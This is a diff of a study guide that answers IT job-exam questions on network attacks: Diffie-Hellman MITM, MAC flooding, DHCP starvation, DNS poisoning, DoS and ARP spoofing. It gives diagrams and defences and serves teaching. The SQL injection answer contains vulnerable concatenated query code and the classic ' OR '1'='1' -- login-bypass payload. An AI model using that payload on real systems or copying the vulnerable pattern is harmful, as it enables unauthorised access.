@@ -253,301 +253,301 @@ Answer: The question asks how DHCP is abused to set up a Man-in-the-Middle Attac
 
 Answer: Diffie-Hellman lets two parties agree a shared secret over an insecure channel, but in its basic form it provides NO AUTHENTICATION. That is exactly the weakness the attack exploits.
 
-    Normal Diffie-Hellman
-    - Public parameters: a prime `p` and a generator `g`.
-    - Alice picks a secret `a` and sends `A = gᵃ mod p`.
-    - Bob picks a secret `b` and sends `B = gᵇ mod p`.
-    - Both compute the shared key `K = gᵃᵇ mod p`.
+   Normal Diffie-Hellman
+   - Public parameters: a prime `p` and a generator `g`.
+   - Alice picks a secret `a` and sends `A = gᵃ mod p`.
+   - Bob picks a secret `b` and sends `B = gᵇ mod p`.
+   - Both compute the shared key `K = gᵃᵇ mod p`.
 
-    The MITM attack with two key pairs
-    ```
-    Alice (secret a)        Mallory (secrets m1, m2)        Bob (secret b)
-         |                          |                            |
-         |---- A = g^a mod p ------>|                            |
-         |                          |---- M1 = g^m1 mod p ------>|
-         |                          |<--- B  = g^b  mod p -------|
-         |<--- M2 = g^m2 mod p -----|                            |
-         |                          |                            |
-    Alice computes                                         Bob computes
-      K1 = (M2)^a = g^(m2*a)                                 K2 = (M1)^b = g^(m1*b)
+   The MITM attack with two key pairs
+   ```
+   Alice (secret a)        Mallory (secrets m1, m2)        Bob (secret b)
+        |                          |                            |
+        |---- A = g^a mod p ------>|                            |
+        |                          |---- M1 = g^m1 mod p ------>|
+        |                          |<--- B  = g^b  mod p -------|
+        |<--- M2 = g^m2 mod p -----|                            |
+        |                          |                            |
+   Alice computes                                         Bob computes
+     K1 = (M2)^a = g^(m2*a)                                 K2 = (M1)^b = g^(m1*b)
 
-    Mallory computes BOTH:
-      K1 = A^m2 = g^(a*m2)        (shared with Alice)
-      K2 = B^m1 = g^(b*m1)        (shared with Bob)
+   Mallory computes BOTH:
+     K1 = A^m2 = g^(a*m2)        (shared with Alice)
+     K2 = B^m1 = g^(b*m1)        (shared with Bob)
 
-    Result: Alice encrypts with K1, Mallory decrypts with K1, re-encrypts with K2
-            and forwards to Bob. Neither Alice nor Bob ever learns that the key
-            they hold is shared with Mallory, not with each other.
-    ```
+   Result: Alice encrypts with K1, Mallory decrypts with K1, re-encrypts with K2
+           and forwards to Bob. Neither Alice nor Bob ever learns that the key
+           they hold is shared with Mallory, not with each other.
+   ```
 
-    - Step 1 — Alice sends `A = gᵃ mod p`, intended for Bob. Mallory intercepts it.
-    - Step 2 — Mallory generates her FIRST key pair with secret `m1`, and sends `M1 = g^m1 mod p` to Bob, pretending to be Alice.
-    - Step 3 — Bob sends `B = gᵇ mod p`, intended for Alice. Mallory intercepts it too.
-    - Step 4 — Mallory generates her SECOND key pair with secret `m2`, and sends `M2 = g^m2 mod p` to Alice, pretending to be Bob.
+   - Step 1 — Alice sends `A = gᵃ mod p`, intended for Bob. Mallory intercepts it.
+   - Step 2 — Mallory generates her FIRST key pair with secret `m1`, and sends `M1 = g^m1 mod p` to Bob, pretending to be Alice.
+   - Step 3 — Bob sends `B = gᵇ mod p`, intended for Alice. Mallory intercepts it too.
+   - Step 4 — Mallory generates her SECOND key pair with secret `m2`, and sends `M2 = g^m2 mod p` to Alice, pretending to be Bob.
 
-    Resulting keys
-    - Alice computes `K1 = (M2)ᵃ = g^(m2·a) mod p` — she believes this is shared with Bob.
-    - Mallory computes the same `K1 = (A)^m2 = g^(a·m2) mod p`.
-    - Bob computes `K2 = (M1)ᵇ = g^(m1·b) mod p` — he believes this is shared with Alice.
-    - Mallory computes the same `K2 = (B)^m1 = g^(b·m1) mod p`.
+   Resulting keys
+   - Alice computes `K1 = (M2)ᵃ = g^(m2·a) mod p` — she believes this is shared with Bob.
+   - Mallory computes the same `K1 = (A)^m2 = g^(a·m2) mod p`.
+   - Bob computes `K2 = (M1)ᵇ = g^(m1·b) mod p` — he believes this is shared with Alice.
+   - Mallory computes the same `K2 = (B)^m1 = g^(b·m1) mod p`.
 
-    Result
-    - Two separate secure channels now exist: Alice ↔ Mallory using K1, and Mallory ↔ Bob using K2.
-    - Mallory decrypts everything Alice sends with K1, reads or alters it, re-encrypts with K2 and forwards to Bob. Neither party notices.
+   Result
+   - Two separate secure channels now exist: Alice ↔ Mallory using K1, and Mallory ↔ Bob using K2.
+   - Mallory decrypts everything Alice sends with K1, reads or alters it, re-encrypts with K2 and forwards to Bob. Neither party notices.
 
-    Why it succeeds
-    - Plain Diffie-Hellman authenticates nobody. Alice has no way to verify that `M2` really came from Bob.
+   Why it succeeds
+   - Plain Diffie-Hellman authenticates nobody. Alice has no way to verify that `M2` really came from Bob.
 
-    Prevention
-    - Authenticated Diffie-Hellman — sign the exchanged values with a digital signature (this is what TLS does, using the server's certificate).
-    - Station-to-Station protocol, which adds mutual signature verification.
-    - Certificates from a trusted CA to bind a public key to an identity.
-    - Pre-shared keys or a password-authenticated key exchange for closed systems.
+   Prevention
+   - Authenticated Diffie-Hellman — sign the exchanged values with a digital signature (this is what TLS does, using the server's certificate).
+   - Station-to-Station protocol, which adds mutual signature verification.
+   - Certificates from a trusted CA to bind a public key to an identity.
+   - Pre-shared keys or a password-authenticated key exchange for closed systems.
 
 9. **What is MAC flooding? How to prevent MAC flooding?** *[Teletalk Assistant Manager (IT) 2023 compact it 466 (ET: N/A)], [Telephone Shilpa Sangstha Ltd. (TSS) Assistant Programmer 2022 compact it 717 (ET: N/A)], [BTCL Assistant Engineer (CSE) 10.01.2017]*
 
 Answer: MAC flooding is a Layer 2 attack in which the attacker floods a switch with frames carrying thousands of fake source MAC addresses, overflowing the switch's CAM table (MAC address table).
 
-    How it works
-    - A switch learns which MAC address is on which port and stores it in the CAM table, which has a fixed size.
-    - The attacker sends a rapid stream of frames with randomly generated source MAC addresses.
-    - The CAM table fills up, and legitimate MAC-to-port mappings are pushed out.
-    - When the switch receives a frame for a destination it no longer has in the table, it must flood it out of every port — behaving like a hub.
-    - The attacker now receives copies of traffic meant for other hosts and can sniff it.
+   How it works
+   - A switch learns which MAC address is on which port and stores it in the CAM table, which has a fixed size.
+   - The attacker sends a rapid stream of frames with randomly generated source MAC addresses.
+   - The CAM table fills up, and legitimate MAC-to-port mappings are pushed out.
+   - When the switch receives a frame for a destination it no longer has in the table, it must flood it out of every port — behaving like a hub.
+   - The attacker now receives copies of traffic meant for other hosts and can sniff it.
 
-    ```
-    STEP 1 - fill the switch's CAM table
-      Attacker ---- thousands of frames with random fake source MACs ----> Switch
-                                                                  CAM table (limited
-                                                                  size) is now full
+   ```
+   STEP 1 - fill the switch's CAM table
+     Attacker ---- thousands of frames with random fake source MACs ----> Switch
+                                                                 CAM table (limited
+                                                                 size) is now full
 
-    STEP 2 - the switch fails open
-      A real frame arrives. The switch cannot find the destination MAC in its
-      full table, so it FLOODS the frame out of every port, exactly like a hub.
+   STEP 2 - the switch fails open
+     A real frame arrives. The switch cannot find the destination MAC in its
+     full table, so it FLOODS the frame out of every port, exactly like a hub.
 
-      Switch ---> Port 1 (victim)
-             ---> Port 2 (attacker)   <- the attacker now sees traffic
-             ---> Port 3 ...             that was never meant for it
+     Switch ---> Port 1 (victim)
+            ---> Port 2 (attacker)   <- the attacker now sees traffic
+            ---> Port 3 ...             that was never meant for it
 
-    PREVENTION
-      - Port security: limit the number of MAC addresses learned per port
-      - 802.1X authentication on each port
-      - Static / sticky MAC entries on critical ports
-      - Monitoring for a sudden surge of new MAC addresses
-    ```
+   PREVENTION
+     - Port security: limit the number of MAC addresses learned per port
+     - 802.1X authentication on each port
+     - Static / sticky MAC entries on critical ports
+     - Monitoring for a sudden surge of new MAC addresses
+   ```
 
-    Impact
-    - Loss of confidentiality — the attacker sniffs traffic that was previously switched privately.
-    - Performance degradation, since the switch broadcasts everything.
-    - It is often the first step towards a Man-in-the-Middle attack.
+   Impact
+   - Loss of confidentiality — the attacker sniffs traffic that was previously switched privately.
+   - Performance degradation, since the switch broadcasts everything.
+   - It is often the first step towards a Man-in-the-Middle attack.
 
-    Prevention
-    - Port security — the primary defence. Limit the number of MAC addresses learned per port (`switchport port-security maximum 2`) and define a violation action (shutdown, restrict or protect).
-    - Sticky MAC — bind the first learned MAC to the port permanently.
-    - 802.1X port authentication so unauthorised devices cannot connect at all.
-    - VLAN segmentation to limit the blast radius.
-    - Disable unused ports and put them in an unused VLAN.
-    - DHCP snooping and Dynamic ARP Inspection alongside, since these attacks are usually combined.
-    - Monitoring — alert on abnormal CAM table growth.
-    - Encryption so that even sniffed traffic is unreadable.
+   Prevention
+   - Port security — the primary defence. Limit the number of MAC addresses learned per port (`switchport port-security maximum 2`) and define a violation action (shutdown, restrict or protect).
+   - Sticky MAC — bind the first learned MAC to the port permanently.
+   - 802.1X port authentication so unauthorised devices cannot connect at all.
+   - VLAN segmentation to limit the blast radius.
+   - Disable unused ports and put them in an unused VLAN.
+   - DHCP snooping and Dynamic ARP Inspection alongside, since these attacks are usually combined.
+   - Monitoring — alert on abnormal CAM table growth.
+   - Encryption so that even sniffed traffic is unreadable.
 
 10. **What is DHCP starvation and how DHCP starvation work with diagram? Write down the related attack introduced by DHCP starvation?** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 753 (ET: N/A)]*
 
 Answer: DHCP starvation is a denial-of-service attack in which the attacker exhausts the DHCP server's pool of IP addresses by flooding it with requests carrying spoofed MAC addresses, so legitimate clients can no longer obtain an address.
 
-    How it works
-    ```
-    STEP 1   Attacker floods DHCPDISCOVER messages, each with a different
-             random spoofed MAC address
-                 Attacker  ---->  DHCP Server
+   How it works
+   ```
+   STEP 1   Attacker floods DHCPDISCOVER messages, each with a different
+            random spoofed MAC address
+                Attacker  ---->  DHCP Server
 
-    STEP 2   The server allocates a lease to every request, believing each one
-             is a different new device
-                 DHCP Server: lease 1, lease 2, lease 3 ... lease N
+   STEP 2   The server allocates a lease to every request, believing each one
+            is a different new device
+                DHCP Server: lease 1, lease 2, lease 3 ... lease N
 
-    STEP 3   The address pool is EXHAUSTED
-                 A genuine new client asks for an address and gets nothing
-                 -> Denial of Service
+   STEP 3   The address pool is EXHAUSTED
+                A genuine new client asks for an address and gets nothing
+                -> Denial of Service
 
-    STEP 4   The attacker now starts a ROGUE DHCP server and answers instead,
-             handing out itself as the gateway and the DNS server
-                 -> every new client's traffic flows through the attacker
-                 -> this is the related attack: ROGUE DHCP / MAN-IN-THE-MIDDLE
+   STEP 4   The attacker now starts a ROGUE DHCP server and answers instead,
+            handing out itself as the gateway and the DNS server
+                -> every new client's traffic flows through the attacker
+                -> this is the related attack: ROGUE DHCP / MAN-IN-THE-MIDDLE
 
-    DEFENCE   DHCP snooping on the switch (trust only the port where the real
-              server lives), port security, and rate-limiting DHCP messages.
-    ```
+   DEFENCE   DHCP snooping on the switch (trust only the port where the real
+             server lives), port security, and rate-limiting DHCP messages.
+   ```
 
-    - Step 1 — the attacker runs a tool (Yersinia, dhcpstarv) that sends thousands of DHCPDISCOVER messages, each with a different randomly generated source MAC address.
-    - Step 2 — the DHCP server treats each as a new client and reserves an address for it.
-    - Step 3 — within seconds the entire scope is leased out to non-existent clients.
-    - Step 4 — a real client requesting an address gets no offer, so it cannot join the network.
+   - Step 1 — the attacker runs a tool (Yersinia, dhcpstarv) that sends thousands of DHCPDISCOVER messages, each with a different randomly generated source MAC address.
+   - Step 2 — the DHCP server treats each as a new client and reserves an address for it.
+   - Step 3 — within seconds the entire scope is leased out to non-existent clients.
+   - Step 4 — a real client requesting an address gets no offer, so it cannot join the network.
 
-    Related attack introduced by DHCP starvation — the Rogue DHCP Server attack
-    - Starvation alone is only a denial of service. Its real purpose is to clear the way for a rogue server.
-    - Once the legitimate server is exhausted, the attacker starts their own DHCP server on the LAN.
-    - It answers clients with a valid IP but sets the default gateway and DNS server to the attacker's machine.
-    - Every packet the client sends now passes through the attacker — a full Man-in-the-Middle attack, enabling sniffing, traffic modification and DNS-based redirection to fake sites.
+   Related attack introduced by DHCP starvation — the Rogue DHCP Server attack
+   - Starvation alone is only a denial of service. Its real purpose is to clear the way for a rogue server.
+   - Once the legitimate server is exhausted, the attacker starts their own DHCP server on the LAN.
+   - It answers clients with a valid IP but sets the default gateway and DNS server to the attacker's machine.
+   - Every packet the client sends now passes through the attacker — a full Man-in-the-Middle attack, enabling sniffing, traffic modification and DNS-based redirection to fake sites.
 
-    Prevention
-    - DHCP snooping — mark only the port facing the real DHCP server as trusted; DHCP OFFER and ACK messages arriving on untrusted ports are dropped, blocking the rogue server.
-    - Rate limiting DHCP messages on untrusted ports (`ip dhcp snooping limit rate 15`), which stops the starvation flood itself.
-    - Port security limiting MAC addresses per port, so thousands of spoofed MACs cannot come from one port.
-    - 802.1X authentication so unauthorised devices never reach the LAN.
-    - Dynamic ARP Inspection built on the DHCP snooping binding table.
+   Prevention
+   - DHCP snooping — mark only the port facing the real DHCP server as trusted; DHCP OFFER and ACK messages arriving on untrusted ports are dropped, blocking the rogue server.
+   - Rate limiting DHCP messages on untrusted ports (`ip dhcp snooping limit rate 15`), which stops the starvation flood itself.
+   - Port security limiting MAC addresses per port, so thousands of spoofed MACs cannot come from one port.
+   - 802.1X authentication so unauthorised devices never reach the LAN.
+   - Dynamic ARP Inspection built on the DHCP snooping binding table.
 
 11. **What is MAC flooding attack? What is the impact of this switch?** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 753 (ET: N/A)]*
 
 Answer: MAC flooding is an attack that overflows a switch's CAM (MAC address) table by sending a rapid stream of frames with thousands of forged source MAC addresses.
 
-    How the attack works
-    - A switch normally learns which MAC address sits on which port and stores that mapping in a fixed-size CAM table.
-    - The attacker sends frames with randomly generated source MACs, filling the table completely.
-    - Legitimate entries are evicted to make room.
+   How the attack works
+   - A switch normally learns which MAC address sits on which port and stores that mapping in a fixed-size CAM table.
+   - The attacker sends frames with randomly generated source MACs, filling the table completely.
+   - Legitimate entries are evicted to make room.
 
-    Impact on the switch
-    - Fails open into hub mode — when the switch receives a frame for a destination no longer in its CAM table, it must flood the frame out of every port. The switch effectively stops switching and starts broadcasting.
-    - Loss of confidentiality — the attacker now receives copies of traffic intended for other hosts and can sniff passwords, emails and session cookies.
-    - Performance degradation — every frame is broadcast, wasting bandwidth on all ports and increasing CPU load on every connected host.
-    - CPU and memory exhaustion on the switch itself.
-    - Gateway to further attacks — sniffed traffic enables session hijacking and Man-in-the-Middle attacks; it is often combined with ARP spoofing.
-    - Possible network instability or crash in extreme cases.
+   Impact on the switch
+   - Fails open into hub mode — when the switch receives a frame for a destination no longer in its CAM table, it must flood the frame out of every port. The switch effectively stops switching and starts broadcasting.
+   - Loss of confidentiality — the attacker now receives copies of traffic intended for other hosts and can sniff passwords, emails and session cookies.
+   - Performance degradation — every frame is broadcast, wasting bandwidth on all ports and increasing CPU load on every connected host.
+   - CPU and memory exhaustion on the switch itself.
+   - Gateway to further attacks — sniffed traffic enables session hijacking and Man-in-the-Middle attacks; it is often combined with ARP spoofing.
+   - Possible network instability or crash in extreme cases.
 
-    Prevention
-    - Port security with a maximum MAC count per port and a violation action of `shutdown` or `restrict`.
-    - Sticky MAC learning so the first learned address is bound to the port.
-    - 802.1X port-based authentication.
-    - VLAN segmentation to limit exposure, and disabling unused ports.
-    - Traffic monitoring to alert on abnormal CAM table growth.
-    - Encryption so sniffed traffic remains unreadable even if the attack succeeds.
+   Prevention
+   - Port security with a maximum MAC count per port and a violation action of `shutdown` or `restrict`.
+   - Sticky MAC learning so the first learned address is bound to the port.
+   - 802.1X port-based authentication.
+   - VLAN segmentation to limit exposure, and disabling unused ports.
+   - Traffic monitoring to alert on abnormal CAM table growth.
+   - Encryption so sniffed traffic remains unreadable even if the attack succeeds.
 
 12. **What is Denial of Service (DoS) is and NAT?** *[NSDA Assistant Maintenance Engineer Date: 04-03-2022 compact it 659 (ET: N/A)]*
 
 Answer:
 
-    DoS (Denial of Service)
-    - An attack that makes a service unavailable to its legitimate users by exhausting bandwidth, CPU, memory or the connection table.
-    - Methods: SYN flood, UDP flood, ICMP flood, Ping of Death, Slowloris, HTTP flood.
-    - DDoS is the distributed version, launched from a botnet of thousands of machines, which makes it far harder to filter.
-    - It attacks the availability leg of the CIA triad — no data is stolen or changed, but nobody can use the service.
-    - Mitigation: rate limiting, firewall and IPS filtering, DDoS scrubbing services, CDN, SYN cookies.
+   DoS (Denial of Service)
+   - An attack that makes a service unavailable to its legitimate users by exhausting bandwidth, CPU, memory or the connection table.
+   - Methods: SYN flood, UDP flood, ICMP flood, Ping of Death, Slowloris, HTTP flood.
+   - DDoS is the distributed version, launched from a botnet of thousands of machines, which makes it far harder to filter.
+   - It attacks the availability leg of the CIA triad — no data is stolen or changed, but nobody can use the service.
+   - Mitigation: rate limiting, firewall and IPS filtering, DDoS scrubbing services, CDN, SYN cookies.
 
-    NAT (Network Address Translation)
-    - A technique that maps private IP addresses inside a network to one or more public IP addresses at the router, so many internal devices can share a single public IP.
-    - Types: Static NAT (one-to-one fixed), Dynamic NAT (one-to-one from a pool), and PAT / NAT overload (many-to-one using different port numbers — the form used in every home router).
-    - Benefits: conserves scarce IPv4 addresses, and hides the internal network structure, which gives a degree of security because internal hosts are not directly reachable from the internet.
-    - Drawback: breaks end-to-end connectivity, which complicates VoIP, peer-to-peer applications and some VPNs.
+   NAT (Network Address Translation)
+   - A technique that maps private IP addresses inside a network to one or more public IP addresses at the router, so many internal devices can share a single public IP.
+   - Types: Static NAT (one-to-one fixed), Dynamic NAT (one-to-one from a pool), and PAT / NAT overload (many-to-one using different port numbers — the form used in every home router).
+   - Benefits: conserves scarce IPv4 addresses, and hides the internal network structure, which gives a degree of security because internal hosts are not directly reachable from the internet.
+   - Drawback: breaks end-to-end connectivity, which complicates VoIP, peer-to-peer applications and some VPNs.
 
-    - The two are unrelated topics: DoS is an attack, NAT is an addressing technique — though NAT does incidentally shield internal hosts from being targeted directly.
+   - The two are unrelated topics: DoS is an attack, NAT is an addressing technique — though NAT does incidentally shield internal hosts from being targeted directly.
 
 13. **What do you understand by DOS attack and Man-in-the-middle attack? Please explain how it can be occurred?** *[BPSC (Ministry of Home Affairs) Assistant Database Administrator (CSE) 2022 compact it 667 (ET: N/A)]*
 
 Answer:
 
-    DoS attack
-    - An attack that denies legitimate users access to a service by exhausting its resources.
+   DoS attack
+   - An attack that denies legitimate users access to a service by exhausting its resources.
 
-    How it occurs
-    - SYN flood — the attacker sends thousands of TCP SYN packets with spoofed source addresses. The server allocates a connection entry and replies SYN-ACK, but the final ACK never arrives. The half-open connection table fills and no new connection can be accepted.
-    - UDP / ICMP flood — raw volume saturates the target's bandwidth.
-    - Amplification — a small spoofed request to a DNS or NTP server produces a large reply directed at the victim, multiplying the attacker's bandwidth many times.
-    - Application layer — Slowloris holds many connections open with partial HTTP requests, exhausting the web server's worker threads with very little traffic.
+   How it occurs
+   - SYN flood — the attacker sends thousands of TCP SYN packets with spoofed source addresses. The server allocates a connection entry and replies SYN-ACK, but the final ACK never arrives. The half-open connection table fills and no new connection can be accepted.
+   - UDP / ICMP flood — raw volume saturates the target's bandwidth.
+   - Amplification — a small spoofed request to a DNS or NTP server produces a large reply directed at the victim, multiplying the attacker's bandwidth many times.
+   - Application layer — Slowloris holds many connections open with partial HTTP requests, exhausting the web server's worker threads with very little traffic.
 
-    Man-in-the-Middle attack
-    - The attacker secretly relays communication between two parties who believe they are talking directly.
+   Man-in-the-Middle attack
+   - The attacker secretly relays communication between two parties who believe they are talking directly.
 
-    How it occurs
-    - ARP spoofing — forged ARP replies poison the victim's and the gateway's caches so traffic flows through the attacker.
-    - Rogue Wi-Fi access point — a fake hotspot with a familiar name; everything the victim sends passes through it.
-    - DNS spoofing — a false DNS answer sends the victim to the attacker's server.
-    - SSL stripping — the attacker silently downgrades HTTPS to HTTP so traffic can be read.
-    - Session hijacking — a stolen session cookie lets the attacker impersonate a logged-in user.
+   How it occurs
+   - ARP spoofing — forged ARP replies poison the victim's and the gateway's caches so traffic flows through the attacker.
+   - Rogue Wi-Fi access point — a fake hotspot with a familiar name; everything the victim sends passes through it.
+   - DNS spoofing — a false DNS answer sends the victim to the attacker's server.
+   - SSL stripping — the attacker silently downgrades HTTPS to HTTP so traffic can be read.
+   - Session hijacking — a stolen session cookie lets the attacker impersonate a logged-in user.
 
-    Prevention summary
-    - Against DoS: rate limiting, filtering, DDoS protection services, SYN cookies, adequate bandwidth.
-    - Against MITM: HTTPS with certificate validation, HSTS, VPN, Dynamic ARP Inspection, DHCP snooping, DNSSEC, and multi-factor authentication.
+   Prevention summary
+   - Against DoS: rate limiting, filtering, DDoS protection services, SYN cookies, adequate bandwidth.
+   - Against MITM: HTTPS with certificate validation, HSTS, VPN, Dynamic ARP Inspection, DHCP snooping, DNSSEC, and multi-factor authentication.
 
 14. **What do you mean by a DNS poisoning attack, and how does it work?** *[GTCL Assistant Engineer (CSE) 2022 compact it 685 (ET: BUET)]*
 
 Answer: DNS poisoning (also called DNS cache poisoning or DNS spoofing) is an attack in which false address records are inserted into a DNS resolver's cache, so that users who type a legitimate domain name are silently sent to the attacker's server.
 
-    How it works
-    ```
-    NORMAL                               AFTER DNS CACHE POISONING
-    ------                               -------------------------
-    User types bank.com                  User types bank.com
-         |                                    |
-         v                                    v
-    DNS resolver  -> asks the real        DNS resolver with a POISONED cache
-         |           name servers              |  returns the ATTACKER's IP
-         v                                     v
-    Real bank server 203.0.113.9          Fake bank site 198.51.100.7
-                                               |
-                                          looks identical,
-                                          steals the login
+   How it works
+   ```
+   NORMAL                               AFTER DNS CACHE POISONING
+   ------                               -------------------------
+   User types bank.com                  User types bank.com
+        |                                    |
+        v                                    v
+   DNS resolver  -> asks the real        DNS resolver with a POISONED cache
+        |           name servers              |  returns the ATTACKER's IP
+        v                                     v
+   Real bank server 203.0.113.9          Fake bank site 198.51.100.7
+                                              |
+                                         looks identical,
+                                         steals the login
 
-    How the cache gets poisoned: the attacker races the real name server and
-    gets a forged reply accepted first, so the wrong IP is stored and served
-    to every user of that resolver until the TTL expires.
+   How the cache gets poisoned: the attacker races the real name server and
+   gets a forged reply accepted first, so the wrong IP is stored and served
+   to every user of that resolver until the TTL expires.
 
-    Defence: DNSSEC (signed records), randomised source ports and query IDs,
-             short TTLs on critical records, DNS over TLS/HTTPS.
-    ```
+   Defence: DNSSEC (signed records), randomised source ports and query IDs,
+            short TTLs on critical records, DNS over TLS/HTTPS.
+   ```
 
-    - Step 1 — the user's resolver does not have `bank.com` in its cache, so it queries an authoritative server.
-    - Step 2 — the attacker floods the resolver with forged DNS responses, guessing the query's transaction ID and source port.
-    - Step 3 — if a forged reply arrives before the genuine one and the ID matches, the resolver accepts it and CACHES the false IP address.
-    - Step 4 — every user of that resolver is now sent to the attacker's server for the whole TTL of the record, even though they typed the correct address.
+   - Step 1 — the user's resolver does not have `bank.com` in its cache, so it queries an authoritative server.
+   - Step 2 — the attacker floods the resolver with forged DNS responses, guessing the query's transaction ID and source port.
+   - Step 3 — if a forged reply arrives before the genuine one and the ID matches, the resolver accepts it and CACHES the false IP address.
+   - Step 4 — every user of that resolver is now sent to the attacker's server for the whole TTL of the record, even though they typed the correct address.
 
-    Other ways it is achieved
-    - Compromising the DNS server itself, altering the local `hosts` file with malware, or a rogue DHCP server handing out a malicious DNS server address.
+   Other ways it is achieved
+   - Compromising the DNS server itself, altering the local `hosts` file with malware, or a rogue DHCP server handing out a malicious DNS server address.
 
-    Impact
-    - Credential theft through pharming (a perfect-looking fake banking site), malware distribution, traffic interception, and censorship or redirection.
-    - It is more dangerous than phishing because the victim does nothing wrong — the URL in the address bar is genuine.
+   Impact
+   - Credential theft through pharming (a perfect-looking fake banking site), malware distribution, traffic interception, and censorship or redirection.
+   - It is more dangerous than phishing because the victim does nothing wrong — the URL in the address bar is genuine.
 
-    Prevention
-    - DNSSEC — digitally signs DNS records so a forged response fails validation. This is the real fix.
-    - Randomised source ports and transaction IDs, making the guessing attack impractical.
-    - DNS over HTTPS (DoH) or DNS over TLS (DoT) to encrypt DNS queries.
-    - Keep resolver software patched, restrict recursion to internal clients, and use trusted resolvers.
-    - HTTPS with certificate validation — even if the DNS is poisoned, the attacker cannot present a valid certificate for the real domain.
+   Prevention
+   - DNSSEC — digitally signs DNS records so a forged response fails validation. This is the real fix.
+   - Randomised source ports and transaction IDs, making the guessing attack impractical.
+   - DNS over HTTPS (DoH) or DNS over TLS (DoT) to encrypt DNS queries.
+   - Keep resolver software patched, restrict recursion to internal clients, and use trusted resolvers.
+   - HTTPS with certificate validation — even if the DNS is poisoned, the attacker cannot present a valid certificate for the real domain.
 
 15. **What is DDoS and SQL Injection attack?** *[Sonali Bank Ltd. Officer IT 2021 compact it 909 (ET: N/A)]*
 
 Answer:
 
-    DDoS (Distributed Denial of Service)
-    - An attack that floods a target service from thousands of compromised machines — a botnet — so that legitimate users cannot access it.
-    - Types: volumetric (UDP flood, DNS amplification), protocol (SYN flood), application layer (HTTP flood, Slowloris).
-    - It attacks availability — nothing is stolen or altered, but the service is unusable.
-    - Mitigation: DDoS scrubbing services, CDN, rate limiting, SYN cookies, over-provisioned bandwidth.
+   DDoS (Distributed Denial of Service)
+   - An attack that floods a target service from thousands of compromised machines — a botnet — so that legitimate users cannot access it.
+   - Types: volumetric (UDP flood, DNS amplification), protocol (SYN flood), application layer (HTTP flood, Slowloris).
+   - It attacks availability — nothing is stolen or altered, but the service is unusable.
+   - Mitigation: DDoS scrubbing services, CDN, rate limiting, SYN cookies, over-provisioned bandwidth.
 
-    SQL Injection
-    - A web attack in which the attacker inserts malicious SQL code into an input field, so the database executes commands the developer never intended.
-    - It works when user input is concatenated directly into a SQL query without validation.
+   SQL Injection
+   - A web attack in which the attacker inserts malicious SQL code into an input field, so the database executes commands the developer never intended.
+   - It works when user input is concatenated directly into a SQL query without validation.
 
-    Example
-    ```sql
-    -- Vulnerable code
-    query = "SELECT * FROM users WHERE username='" + input + "' AND password='" + pass + "'";
+   Example
+   ```sql
+   -- Vulnerable code
+   query = "SELECT * FROM users WHERE username='" + input + "' AND password='" + pass + "'";
 
-    -- Attacker enters this as the username:
-    ' OR '1'='1' --
+   -- Attacker enters this as the username:
+   ' OR '1'='1' --
 
-    -- The query becomes:
-    SELECT * FROM users WHERE username='' OR '1'='1' --' AND password=''
-    ```
-    - `'1'='1'` is always true and `--` comments out the password check, so the attacker logs in without any password.
+   -- The query becomes:
+   SELECT * FROM users WHERE username='' OR '1'='1' --' AND password=''
+   ```
+   - `'1'='1'` is always true and `--` comments out the password check, so the attacker logs in without any password.
 
-    Impact
-    - Authentication bypass, reading the entire database, modifying or deleting records, and in some configurations executing operating system commands.
+   Impact
+   - Authentication bypass, reading the entire database, modifying or deleting records, and in some configurations executing operating system commands.
 
-    Prevention
-    - Parameterised queries / prepared statements — the single most effective fix, because data is never treated as code.
-    - Stored procedures with parameters, input validation and whitelisting.
-    - Least-privilege database accounts — the web application should never connect as `root` or `sa`.
-    - Web Application Firewall as an additional layer, and generic error messages so the database structure is not revealed.
+   Prevention
+   - Parameterised queries / prepared statements — the single most effective fix, because data is never treated as code.
+   - Stored procedures with parameters, input validation and whitelisting.
+   - Least-privilege database accounts — the web application should never connect as `root` or `sa`.
+   - Web Application Firewall as an additional layer, and generic error messages so the database structure is not revealed.
 
    Two different attack families
    ![A botnet of compromised machines flooding a target server with traffic in a distributed denial-of-service attack](images/ddos-botnet-gfg.png)
@@ -562,43 +562,43 @@ Answer:
 
 Answer: ARP spoofing is an attack in which forged ARP reply messages are sent on a LAN to bind the attacker's MAC address to another host's IP address, so traffic for that host is delivered to the attacker.
 
-    Diagram
-    ```
-    BEFORE                                AFTER ARP SPOOFING
-    ------                                ------------------
-    Victim 192.168.1.10                   Victim 192.168.1.10
-         |  direct                             |  (cache now says the gateway
-         v                                     v   is at the attacker's MAC)
-    Gateway 192.168.1.1                   Attacker 192.168.1.50
-                                               |  reads / modifies
-                                               v  then forwards on
-                                          Gateway 192.168.1.1
+   Diagram
+   ```
+   BEFORE                                AFTER ARP SPOOFING
+   ------                                ------------------
+   Victim 192.168.1.10                   Victim 192.168.1.10
+        |  direct                             |  (cache now says the gateway
+        v                                     v   is at the attacker's MAC)
+   Gateway 192.168.1.1                   Attacker 192.168.1.50
+                                              |  reads / modifies
+                                              v  then forwards on
+                                         Gateway 192.168.1.1
 
-    Why this launches a Man-in-the-Middle attack:
-      ARP has NO authentication. A host accepts any ARP reply it receives,
-      even one it never asked for. By poisoning both caches - the victim's and
-      the gateway's - the attacker is placed in the middle of the conversation
-      while both ends still believe they are talking directly to each other.
-      Because the attacker forwards the traffic on, nothing appears broken.
-    ```
+   Why this launches a Man-in-the-Middle attack:
+     ARP has NO authentication. A host accepts any ARP reply it receives,
+     even one it never asked for. By poisoning both caches - the victim's and
+     the gateway's - the attacker is placed in the middle of the conversation
+     while both ends still believe they are talking directly to each other.
+     Because the attacker forwards the traffic on, nothing appears broken.
+   ```
 
-    How it works
-    - Step 1 — the attacker connects to the same LAN and identifies the victim and the gateway.
-    - Step 2 — sends a forged ARP reply to the victim: "192.168.1.1 is at [attacker's MAC]".
-    - Step 3 — sends a forged ARP reply to the gateway: "192.168.1.10 is at [attacker's MAC]".
-    - Step 4 — both caches are poisoned. All traffic between victim and gateway now flows through the attacker.
-    - Step 5 — the attacker enables IP forwarding, so packets still reach their destination and the victim notices nothing.
+   How it works
+   - Step 1 — the attacker connects to the same LAN and identifies the victim and the gateway.
+   - Step 2 — sends a forged ARP reply to the victim: "192.168.1.1 is at [attacker's MAC]".
+   - Step 3 — sends a forged ARP reply to the gateway: "192.168.1.10 is at [attacker's MAC]".
+   - Step 4 — both caches are poisoned. All traffic between victim and gateway now flows through the attacker.
+   - Step 5 — the attacker enables IP forwarding, so packets still reach their destination and the victim notices nothing.
 
